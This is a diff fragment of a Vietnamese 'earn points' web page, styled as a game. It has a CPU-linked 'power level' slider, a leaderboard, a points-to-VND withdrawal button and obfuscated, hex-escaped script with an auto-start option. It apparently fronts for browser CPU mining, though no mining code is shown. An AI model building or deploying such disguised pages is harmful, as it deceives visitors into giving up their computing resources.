rClass=rank===1?'r1':rank===2?'r2':rank===3?'r3':'rn';const rowClass=(rank===1?'\x67\x6f\x6c\x64':rank===2?'\x73\x69\x6c\x76\x65\x72':rank===3?'\x62\x72\x6f\x6e\x7a\x65':'')+(isMe?'\x20\x6d\x65':'');const av=avatars[i % avatars.length];return `<div class="lb-item ${rowClass}"><div class="lb-rank ${rClass}">${rank}</div><div class="lb-player"><span class="lb-avatar">${av}</span><span class="lb-name">${p.playerId}${isMe?'\x20\x28\x59\x6f\x75\x29':''}</span><span class="lb-level">Lv.${p.level||1}</span></div><div class="lb-points">${(p.points||0).toLocaleString()}</div></div>`;}).join('');el.statRank.textContent=myRank;}catch (e){console.error('\x4c\x42\x20\x45\x72\x72\x6f\x72\x3a',e);el.lbList.innerHTML='\x3c\x64\x69\x76\x20\x63\x6c\x61\x73\x73\x3d\x22\x6c\x62\x2d\x65\x6d\x70\x74\x79\x22\x3e\x3c\x64\x69\x76\x20\x63\x6c\x61\x73\x73\x3d\x22\x6c\x62\x2d\x65\x6d\x70\x74\x79\x2d\x69\x63\x6f\x6e\x22\x3e\x274c\x3c\x2f\x64\x69\x76\x3e\x3c\x70\x3e\x43\x6f\x6e\x6e\x65\x63\x74\x69\x6f\x6e\x20\x66\x61\x69\x6c\x65\x64\x3c\x2f\x70\x3e\x3c\x2f\x64\x69\x76\x3e';}}updateShareLink();setInterval(fetchLeaderboard,2000);fetchLeaderboard();if (urlParams.get('\x61\x75\x74\x6f')&&el.playerId.value.startsWith('P')){setTimeout(toggleGame,1000);}</script></body></html>
+<!DOCTYPE html>
+<html lang="vi">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Treo - Earn Points</title>
+    <meta name="description" content="Treo - Compete. Earn. Dominate.">
+    <link rel="icon"
+        href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🎮</text></svg>" />
+
+    <link
+        href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;600;700;800;900&family=Rajdhani:wght@300;400;500;600;700&display=swap"
+        rel="stylesheet" />
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --bg-primary: #0a0a0f;
+            --bg-secondary: #12121a;
+            --bg-card: linear-gradient(135deg, rgba(20, 20, 35, 0.9), rgba(10, 10, 20, 0.95));
+
+            --neon-purple: #a855f7;
+            --neon-cyan: #22d3ee;
+            --neon-pink: #f472b6;
+            --neon-green: #4ade80;
+            --neon-yellow: #facc15;
+            --neon-red: #f87171;
+
+            --text-white: #ffffff;
+            --text-gray: #9ca3af;
+            --text-dark: #6b7280;
+
+            --glow-purple: 0 0 20px rgba(168, 85, 247, 0.5), 0 0 40px rgba(168, 85, 247, 0.3);
+            --glow-cyan: 0 0 20px rgba(34, 211, 238, 0.5), 0 0 40px rgba(34, 211, 238, 0.3);
+            --glow-pink: 0 0 20px rgba(244, 114, 182, 0.5);
+
+            --font-display: 'Orbitron', sans-serif;
+            --font-body: 'Rajdhani', sans-serif;
+        }
+
+        body {
+            font-family: var(--font-body);
+            background: var(--bg-primary);
+            color: var(--text-white);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        /* Animated Background */
+        .bg-animation {
+            position: fixed;
+            inset: 0;
+            z-index: -2;
+            background:
+                radial-gradient(ellipse at 20% 20%, rgba(168, 85, 247, 0.15) 0%, transparent 50%),
+                radial-gradient(ellipse at 80% 80%, rgba(34, 211, 238, 0.1) 0%, transparent 50%),
+                radial-gradient(ellipse at 50% 50%, rgba(244, 114, 182, 0.05) 0%, transparent 70%);
+            animation: bgPulse 8s ease-in-out infinite;
+        }
+
+        @keyframes bgPulse {
+
+            0%,
+            100% {
+                opacity: 1;
+            }
+
+            50% {
+                opacity: 0.7;
+            }
+        }
+
+        /* Grid Lines */
+        .grid-overlay {
+            position: fixed;
+            inset: 0;
+            z-index: -1;
+            background-image:
+                linear-gradient(rgba(168, 85, 247, 0.03) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(168, 85, 247, 0.03) 1px, transparent 1px);
+            background-size: 60px 60px;
+            animation: gridMove 20s linear infinite;
+        }
+
+        @keyframes gridMove {
+            0% {
+                transform: translateY(0);
+            }
+
+            100% {
+                transform: translateY(60px);
+            }
+        }
+
+        /* Main Container */
+        .game-container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 1rem;
+            min-height: 100vh;
+        }
+
+        /* Header */
+        .game-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1rem 2rem;
+            background: var(--bg-card);
+            border: 1px solid rgba(168, 85, 247, 0.3);
+            border-radius: 16px;
+            margin-bottom: 1.5rem;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .game-header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--neon-purple), var(--neon-cyan), transparent);
+        }
+
+        .logo-section {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .logo-icon {
+            width: 60px;
+            height: 60px;
+            background: linear-gradient(135deg, var(--neon-purple), var(--neon-pink));
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 2rem;
+            box-shadow: var(--glow-purple);
+            animation: logoFloat 3s ease-in-out infinite;
+        }
+
+        @keyframes logoFloat {
+
+            0%,
+            100% {
+                transform: translateY(0);
+            }
+
+            50% {
+                transform: translateY(-5px);
+            }
+        }
+
+        .logo-text h1 {
+            font-family: var(--font-display);
+            font-size: 1.8rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, var(--neon-purple), var(--neon-cyan));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 0 30px rgba(168, 85, 247, 0.5);
+        }
+
+        .logo-text span {
+            font-size: 0.7rem;
+            color: var(--text-gray);
+            letter-spacing: 4px;
+            text-transform: uppercase;
+        }
+
+        .header-actions {
+            display: flex;
+            gap: 1rem;
+        }
+
+        .btn-discord {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            padding: 0.75rem 1.25rem;
+            background: linear-gradient(135deg, #5865F2, #4752c4);
+            border: none;
+            border-radius: 10px;
+            color: white;
+            font-family: var(--font-body);
+            font-weight: 600;
+            font-size: 0.9rem;
+            text-decoration: none;
+            transition: all 0.3s;
+        }
+
+        .btn-discord:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 25px rgba(88, 101, 242, 0.5);
+        }
+
+        .status-live {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            padding: 0.75rem 1.25rem;
+            background: rgba(74, 222, 128, 0.1);
+            border: 1px solid rgba(74, 222, 128, 0.3);
+            border-radius: 10px;
+        }
+
+        .live-dot {
+            width: 10px;
+            height: 10px;
+            background: var(--neon-green);
+            border-radius: 50%;
+            animation: livePulse 1.5s infinite;
+        }
+
+        @keyframes livePulse {
+
+            0%,
+            100% {
+                box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.7);
+            }
+
+            50% {
+                box-shadow: 0 0 0 8px rgba(74, 222, 128, 0);
+            }
+        }
+
+        /* Main Grid */
+        .game-grid {
+            display: grid;
+            grid-template-columns: 400px 1fr;
+            gap: 1.5rem;
+        }
+
+        /* Game Card Base */
+        .game-card {
+            background: var(--bg-card);
+            border: 1px solid rgba(168, 85, 247, 0.2);
+            border-radius: 20px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .game-card::before {
+            content: '';
+            position: absolute;
+            inset: 0;
+            border-radius: 20px;
+            padding: 1px;
+            background: linear-gradient(135deg, rgba(168, 85, 247, 0.5), rgba(34, 211, 238, 0.2), rgba(244, 114, 182, 0.3));
+            -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+            mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+            -webkit-mask-composite: xor;
+            mask-composite: exclude;
+            pointer-events: none;
+        }
+
+        /* Player Panel */
+        .player-panel {
+            padding: 2rem;
+        }
+
+        .score-display {
+            text-align: center;
+            padding: 2rem;
+            background: radial-gradient(circle at center, rgba(168, 85, 247, 0.15), transparent 70%);
+            border-radius: 20px;
+            margin-bottom: 2rem;
+        }
+
+        .score-label {
+            font-family: var(--font-display);
+            font-size: 0.75rem;
+            color: var(--neon-cyan);
+            letter-spacing: 4px;
+            text-transform: uppercase;
+            margin-bottom: 0.5rem;
+        }
+
+        .score-value {
+            font-family: var(--font-display);
+            font-size: 4.5rem;
+            font-weight: 900;
+            background: linear-gradient(180deg, #fff 0%, var(--neon-purple) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            line-height: 1;
+            text-shadow: 0 0 60px rgba(168, 85, 247, 0.5);
+        }
+
+        .score-pts {
+            font-family: var(--font-display);
+            font-size: 0.9rem;
+            color: var(--neon-pink);
+            letter-spacing: 2px;
+            margin-top: 0.5rem;
+        }
+
+        /* Avatar */
+        .player-avatar {
+            width: 140px;
+            height: 140px;
+            margin: 0 auto 2rem;
+            position: relative;
+        }
+
+        .avatar-ring {
+            position: absolute;
+            inset: -10px;
+            border-radius: 50%;
+            background: conic-gradient(from 0deg, var(--neon-purple), var(--neon-cyan), var(--neon-pink), var(--neon-purple));
+            animation: avatarSpin 4s linear infinite;
+            opacity: 0.7;
+        }
+
+        .avatar-ring.active {
+            opacity: 1;
+            animation: avatarSpinFast 2s linear infinite;
+        }
+
+        @keyframes avatarSpin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        @keyframes avatarSpinFast {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        .avatar-inner {
+            position: absolute;
+            inset: 3px;
+            background: var(--bg-primary);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .avatar-emoji {
+            font-size: 4rem;
+            transition: transform 0.3s;
+        }
+
+        .avatar-emoji.active {
+            animation: emojiPulse 0.5s ease-in-out infinite alternate;
+        }
+
+        @keyframes emojiPulse {
+            0% {
+                transform: scale(1);
+            }
+
+            100% {
+                transform: scale(1.1);
+            }
+        }
+
+        /* Form Controls */
+        .control-section {
+            display: flex;
+            flex-direction: column;
+            gap: 1.25rem;
+        }
+
+        .input-box {
+            position: relative;
+        }
+
+        .input-label {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 0.5rem;
+        }
+
+        .input-label span {
+            font-family: var(--font-display);
+            font-size: 0.7rem;
+            color: var(--neon-cyan);
+            letter-spacing: 2px;
+        }
+
+        .btn-generate {
+            background: rgba(168, 85, 247, 0.2);
+            border: 1px solid rgba(168, 85, 247, 0.5);
+            color: var(--neon-purple);
+            padding: 0.3rem 0.75rem;
+            border-radius: 6px;
+            font-family: var(--font-display);
+            font-size: 0.65rem;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .btn-generate:hover {
+            background: rgba(168, 85, 247, 0.4);
+            box-shadow: var(--glow-purple);
+        }
+
+        .game-input {
+            width: 100%;
+            padding: 1rem 1.25rem;
+            background: rgba(0, 0, 0, 0.4);
+            border: 1px solid rgba(168, 85, 247, 0.3);
+            border-radius: 12px;
+            color: var(--text-white);
+            font-family: var(--font-display);
+            font-size: 1rem;
+            transition: all 0.3s;
+        }
+
+        .game-input:focus {
+            outline: none;
+            border-color: var(--neon-purple);
+            box-shadow: 0 0 20px rgba(168, 85, 247, 0.2);
+        }
+
+        .game-input::placeholder {
+            color: var(--text-dark);
+        }
+
+        /* Power Slider */
+        .power-box {
+            background: linear-gradient(135deg, rgba(250, 204, 21, 0.05), rgba(248, 113, 113, 0.05));
+            border: 1px solid rgba(250, 204, 21, 0.2);
+            border-radius: 16px;
+            padding: 1.25rem;
+        }
+
+        .power-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 1rem;
+        }
+
+        .power-title {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            font-family: var(--font-display);
+            font-size: 0.75rem;
+            color: var(--neon-yellow);
+            letter-spacing: 2px;
+        }
+
+        .power-value {
+            font-family: var(--font-display);
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--neon-yellow);
+            text-shadow: 0 0 20px rgba(250, 204, 21, 0.5);
+        }
+
+        .power-slider {
+            width: 100%;
+            height: 10px;
+            -webkit-appearance: none;
+            background: linear-gradient(90deg, var(--neon-green), var(--neon-yellow), var(--neon-red));
+            border-radius: 10px;
+            cursor: pointer;
+        }
+
+        .power-slider::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 28px;
+            height: 28px;
+            background: linear-gradient(135deg, #fff, #ddd);
+            border-radius: 50%;
+            cursor: pointer;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.5);
+            transition: transform 0.2s;
+        }
+
+        .power-slider::-webkit-slider-thumb:hover {
+            transform: scale(1.15);
+        }
+
+        .power-hint {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            margin-top: 1rem;
+            padding: 0.75rem;
+            background: rgba(250, 204, 21, 0.1);
+            border-radius: 8px;
+            font-size: 0.75rem;
+            color: var(--neon-yellow);
+        }
+
+        /* Play Button */
+        .btn-play {
+            width: 100%;
+            padding: 1.25rem;
+            border: none;
+            border-radius: 14px;
+            font-family: var(--font-display);
+            font-size: 1.1rem;
+            font-weight: 700;
+            letter-spacing: 2px;
+            cursor: pointer;
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn-play.start {
+            background: linear-gradient(135deg, var(--neon-green), #16a34a);
+            color: #000;
+            box-shadow: 0 4px 30px rgba(74, 222, 128, 0.4);
+        }
+
+        .btn-play.start:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 40px rgba(74, 222, 128, 0.6);
+        }
+
+        .btn-play.stop {
+            background: linear-gradient(135deg, var(--neon-red), #dc2626);
+            color: #fff;
+            box-shadow: 0 4px 30px rgba(248, 113, 113, 0.4);
+        }
+
+        .btn-play.start::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: linear-gradient(45deg, transparent, rgba(255, 255, 255, 0.1), transparent);
+            animation: btnShine 3s infinite;
+        }
+
+        @keyframes btnShine {
+            0% {
+                transform: translateX(-100%) rotate(45deg);
+            }
+
+            100% {
+                transform: translateX(100%) rotate(45deg);
+            }
+        }
+
+        .game-status {
+            text-align: center;
+            margin-top: 1rem;
+            font-size: 0.85rem;
+            color: var(--text-gray);
+        }
+
+        .game-status.active {
+            color: var(--neon-green);
+        }
+
+        /* Right Panel */
+        .right-panel {
+            display: flex;
+            flex-direction: column;
+            gap: 1.5rem;
+        }
+
+        /* Stats Row */
+        .stats-row {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 1rem;
+        }
+
+        .stat-card {
+            background: var(--bg-card);
+            border: 1px solid rgba(34, 211, 238, 0.2);
+            border-radius: 16px;
+            padding: 1.25rem;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .stat-card::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: linear-gradient(90deg, var(--neon-purple), var(--neon-cyan));
+        }
+
+        .stat-icon {
+            font-size: 1.75rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .stat-value {
+            font-family: var(--font-display);
+            font-size: 1.75rem;
+            font-weight: 700;
+            color: var(--text-white);
+        }
+
+        .stat-label {
+            font-family: var(--font-display);
+            font-size: 0.65rem;
+            color: var(--text-gray);
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            margin-top: 0.25rem;
+        }
+
+        /* Leaderboard */
+        .leaderboard {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .lb-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1.25rem 1.5rem;
+            border-bottom: 1px solid rgba(168, 85, 247, 0.2);
+        }
+
+        .lb-title {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+            font-family: var(--font-display);
+            font-size: 1rem;
+            font-weight: 700;
+            letter-spacing: 1px;
+        }
+
+        .lb-title span:first-child {
+            font-size: 1.5rem;
+        }
+
+        .lb-total {
+            text-align: right;
+        }
+
+        .lb-total-label {
+            font-size: 0.6rem;
+            color: var(--text-gray);
+            letter-spacing: 2px;
+        }
+
+        .lb-total-value {
+            font-family: var(--font-display);
+            font-size: 1.1rem;
+            font-weight: 700;
+            color: var(--neon-cyan);
+        }
+
+        .lb-list {
+            flex: 1;
+            overflow-y: auto;
+            padding: 0.5rem;
+            min-height: 400px;
+        }
+
+        .lb-item {
+            display: grid;
+            grid-template-columns: 50px 1fr 100px;
+            align-items: center;
+            padding: 0.85rem 1rem;
+            border-radius: 12px;
+            margin-bottom: 4px;
+            transition: all 0.2s;
+            border: 1px solid transparent;
+        }
+
+        .lb-item:hover {
+            background: rgba(168, 85, 247, 0.1);
+            border-color: rgba(168, 85, 247, 0.2);
+        }
+
+        .lb-item.me {
+            background: linear-gradient(135deg, rgba(168, 85, 247, 0.2), rgba(34, 211, 238, 0.1));
+            border-color: var(--neon-purple);
+        }
+
+        .lb-item.gold {
+            background: linear-gradient(135deg, rgba(250, 204, 21, 0.1), transparent);
+        }
+
+        .lb-item.silver {
+            background: linear-gradient(135deg, rgba(156, 163, 175, 0.08), transparent);
+        }
+
+        .lb-item.bronze {
+            background: linear-gradient(135deg, rgba(180, 83, 9, 0.08), transparent);
+        }
+
+        .lb-rank {
+            width: 36px;
+            height: 36px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 10px;
+            font-family: var(--font-display);
+            font-weight: 700;
+            font-size: 0.8rem;
+        }
+
+        .lb-rank.r1 {
+            background: linear-gradient(135deg, #fbbf24, #f59e0b);
+            color: #000;
+        }
+
+        .lb-rank.r2 {
+            background: linear-gradient(135deg, #9ca3af, #6b7280);
+            color: #000;
+        }
+
+        .lb-rank.r3 {
+            background: linear-gradient(135deg, #b45309, #92400e);
+            color: #fff;
+        }
+
+        .lb-rank.rn {
+            background: rgba(255, 255, 255, 0.05);
+            color: var(--text-gray);
+        }
+
+        .lb-player {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+            padding-left: 0.5rem;
+        }
+
+        .lb-avatar {
+            font-size: 1.5rem;
+        }
+
+        .lb-name {
+            font-weight: 600;
+            font-size: 0.9rem;
+        }
+
+        .lb-level {
+            font-family: var(--font-display);
+            font-size: 0.55rem;
+            background: rgba(34, 211, 238, 0.2);
+            color: var(--neon-cyan);
+            padding: 0.15rem 0.5rem;
+            border-radius: 4px;
+            margin-left: 0.5rem;
+        }
+
+        .lb-points {
+            font-family: var(--font-display);
+            font-size: 1rem;
+            font-weight: 700;
+            color: var(--neon-pink);
+            text-align: right;
+        }
+
+        .lb-empty {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 4rem 2rem;
+            color: var(--text-gray);
+        }
+
+        .lb-empty-icon {
+            font-size: 3rem;
+            margin-bottom: 1rem;
+            opacity: 0.5;
+        }
+
+        /* Share Section */
+        .share-section {
+            padding: 1.25rem 1.5rem;
+            border-top: 1px solid rgba(168, 85, 247, 0.2);
+        }
+
+        .share-title {
+            font-family: var(--font-display);
+            font-size: 0.7rem;
+            color: var(--neon-cyan);
+            letter-spacing: 2px;
+            margin-bottom: 0.75rem;
+        }
+
+        .share-box {
+            display: flex;
+            gap: 0.5rem;
+        }
+
+        .share-input {
+            flex: 1;
+            padding: 0.6rem 0.75rem;
+            background: rgba(0, 0, 0, 0.4);
+            border: 1px solid rgba(34, 211, 238, 0.3);
+            border-radius: 8px;
+            color: var(--text-gray);
+            font-family: var(--font-display);
+            font-size: 0.7rem;
+        }
+
+        .btn-copy {
+            padding: 0.6rem 1rem;
+            background: var(--neon-cyan);
+            border: none;
+            border-radius: 8px;
+            color: #000;
+            font-family: var(--font-display);
+            font-size: 0.7rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .btn-copy:hover {
+            box-shadow: var(--glow-cyan);
+        }
+
+        /* Floating Effects */
+        .float-text {
+            position: fixed;
+            font-family: var(--font-display);
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--neon-pink);
+            pointer-events: none;
+            z-index: 1000;
+            text-shadow: 0 0 20px rgba(244, 114, 182, 0.8);
+            animation: floatAway 1s ease-out forwards;
+        }
+
+        @keyframes floatAway {
+            0% {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+
+            100% {
+                opacity: 0;
+                transform: translateY(-80px) scale(1.5);
+            }
+        }
+
+        /* Mobile */
+        @media (max-width: 900px) {
+            .game-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .game-header {
+                flex-direction: column;
+                gap: 1rem;
+                padding: 1rem;
+            }
+
+            .header-actions {
+                width: 100%;
+                justify-content: center;
+            }
+
+            .stats-row {
+                grid-template-columns: repeat(3, 1fr);
+                gap: 0.5rem;
+            }
+        }
+
+        /* Scrollbar */
+        ::-webkit-scrollbar {
+            width: 6px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: transparent;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: rgba(168, 85, 247, 0.3);
+            border-radius: 10px;
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: var(--neon-purple);
+        }
+
+        /* === WITHDRAW === */
+        .withdraw-card {
+            background: linear-gradient(135deg, rgba(74, 222, 128, 0.1), rgba(34, 211, 238, 0.05));
+            border: 1px solid rgba(74, 222, 128, 0.3);
+            border-radius: 16px;
+            padding: 1rem 1.25rem;
+            margin-bottom: 1rem;
+        }
+
+        .withdraw-info {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 1rem;
+        }
+
+        .withdraw-rate {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .rate-icon {
+            font-size: 2rem;
+        }
+
+        .rate-text {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .rate-title {
+            font-family: var(--font-display);
+            font-size: 0.6rem;
+            color: var(--text-gray);
+            letter-spacing: 2px;
+        }
+
+        .rate-value {
+            font-family: var(--font-display);
+            font-size: 0.9rem;
+            font-weight: 700;
+            color: var(--neon-green);
+        }
+
+        .btn-withdraw {
+            padding: 0.75rem 1.5rem;
+            background: linear-gradient(135deg, var(--neon-green), #16a34a);
+            border: none;
+            border-radius: 10px;
+            color: #000;
+            font-family: var(--font-display);
+            font-size: 0.8rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            white-space: nowrap;
+        }
+
+        .btn-withdraw:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 25px rgba(74, 222, 128, 0.5);
+        }
+
+        /* Modal */
+        .modal-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(5px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+            opacity: 0;
+            visibility: hidden;
+            transition: all 0.3s;
+        }
+
+        .modal-overlay.show {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-box {
+            background: var(--bg-card);
+            border: 1px solid rgba(168, 85, 247, 0.5);
+            border-radius: 24px;
+            padding: 2.5rem;
+            max-width: 420px;
+            text-align: center;
+            transform: scale(0.9);
+            transition: transform 0.3s;
+        }
+
+        .modal-overlay.show .modal-box {
+            transform: scale(1);
+        }
+
+        .modal-icon {
+            font-size: 4rem;
+            margin-bottom: 1rem;
+        }
+
+        .modal-title {
+            font-family: var(--font-display);
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--neon-yellow);
+            margin-bottom: 0.5rem;
+        }
+
+        .modal-badge {
+            display: inline-block;
+            background: linear-gradient(135deg, var(--neon-yellow), #f59e0b);
+            color: #000;
+            font-family: var(--font-display);
+            font-size: 0.7rem;
+            font-weight: 700;
+            padding: 0.3rem 0.75rem;
+            border-radius: 20px;
+            margin-bottom: 1rem;
+        }
+
+        .modal-text {
+            color: var(--text-gray);
+            line-height: 1.6;
+            margin-bottom: 1.5rem;
+        }
+
+        .modal-text strong {
+            color: var(--text-white);
+        }
+
+        .btn-discord-modal {
+            display: inline-flex;
+            align-items: center;
+            gap: 0.5rem;
+            padding: 1rem 2rem;
+            background: linear-gradient(135deg, #5865F2, #4752c4);
+            border: none;
+            border-radius: 12px;
+            color: white;
+            font-family: var(--font-display);
+            font-weight: 600;
+            font-size: 0.9rem;
+            text-decoration: none;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 1rem;
+        }
+
+        .btn-discord-modal:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 25px rgba(88, 101, 242, 0.5);
+        }
+
+        .btn-close-modal {
+            background: transparent;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            color: var(--text-gray);
+            padding: 0.5rem 1.5rem;
+            border-radius: 8px;
+            font-family: var(--font-display);
+            font-size: 0.75rem;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .btn-close-modal:hover {
+            border-color: var(--text-white);
+            color: var(--text-white);
+        }
+    </style>
+</head>
+
+<body>
+    <div class="bg-animation"></div>
+    <div class="grid-overlay"></div>
+
+    <div class="game-container">
+        <!-- Header -->
+        <header class="game-header">
+            <div class="logo-section">
+                <div class="logo-icon">🎮</div>
+                <div class="logo-text">
+                    <h1>TREO</h1>
+                    <span>EARN POINTS • BETA 1.0</span>
+                </div>
+            </div>
+            <div class="header-actions">
+                <a href="https://discord.gg/dNxvYV7b" target="_blank" class="btn-discord">
+                    <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor">
+                        <path
+                            d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.028C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028c.462-.63.874-1.295 1.226-1.994.021-.041.001-.09-.041-.106a13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128c.126-.094.252-.192.372-.292a.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.3 12.3 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03z" />
+                    </svg>
+                    Discord
+                </a>
+                <div class="status-live">
+                    <div class="live-dot"></div>
+                    <span>LIVE</span>
+                </div>
+            </div>
+        </header>
+
+        <!-- Main Content -->
+        <main class="game-grid">
+            <!-- Left: Player Control -->
+            <div class="game-card player-panel">
+                <div class="score-display">
+                    <div class="score-label">YOUR SCORE</div>
+                    <div class="score-value" id="my-score">0</div>
+                    <div class="score-pts">POINTS</div>
+                </div>
+
+                <div class="player-avatar">
+                    <div class="avatar-ring" id="avatar-ring"></div>
+                    <div class="avatar-inner">
+                        <span class="avatar-emoji" id="avatar-emoji">🎮</span>
+                    </div>
+                </div>
+
+                <form id="game-form" class="control-section">
+                    <div class="input-box">
+                        <div class="input-label">
+                            <span>PLAYER ID</span>
+                            <button type="button" id="gen-btn" class="btn-generate">⚡ GENERATE</button>
+                        </div>
+                        <input type="text" id="player-id" class="game-input" placeholder="Click Generate..." required />
+                    </div>
+
+                    <div class="power-box">
+                        <div class="power-header">
+                            <div class="power-title">
+                                <span>⚡</span>
+                                <span>POWER LEVEL</span>
+                            </div>
+                            <div class="power-value" id="power-val">4</div>
+                        </div>
+                        <input type="range" id="power-input" min="1" max="16" value="4" class="power-slider" />
+                        <div class="power-hint">
+                            <span>💻</span>
+                            <span id="cpu-info">Detecting CPU...</span>
+                        </div>
+                    </div>
+
+                    <button type="submit" id="play-btn" class="btn-play start">
+                        ▶ START BATTLE
+                    </button>
+                    <div class="game-status" id="game-status">Ready to play</div>
+                </form>
+            </div>
+
+            <!-- Right: Stats & Leaderboard -->
+            <div class="right-panel">
+                <div class="stats-row">
+                    <div class="stat-card">
+                        <div class="stat-icon">⭐</div>
+                        <div class="stat-value" id="stat-pts">0</div>
+                        <div class="stat-label">POINTS</div>
+                    </div>
+                    <div class="stat-card">
+                        <div class="stat-icon">🏆</div>
+                        <div class="stat-value" id="stat-rank">--</div>
+                        <div class="stat-label">RANK</div>
+                    </div>
+                    <div class="stat-card">
+                        <div class="stat-icon">👥</div>
+                        <div class="stat-value" id="stat-online">0</div>
+                        <div class="stat-label">ONLINE</div>
+                    </div>
+                </div>
+
+                <!-- Withdraw Section -->
+                <div class="withdraw-card">
+                    <div class="withdraw-info">
+                        <div class="withdraw-rate">
+                            <span class="rate-icon">💰</span>
+                            <div class="rate-text">
+                                <span class="rate-title">TỶ GIÁ QUY ĐỔI</span>
+                                <span class="rate-value">10,000 Points = 10,000 VND</span>
+                            </div>
+                        </div>
+                        <button type="button" id="withdraw-btn" class="btn-withdraw">
+                            💸 RÚT ĐIỂM
+                        </button>
+                    </div>
+                </div>
+
+                <div class="game-card leaderboard">
+                    <div class="lb-header">
+                        <div class="lb-title">
+                            <span>🏆</span>
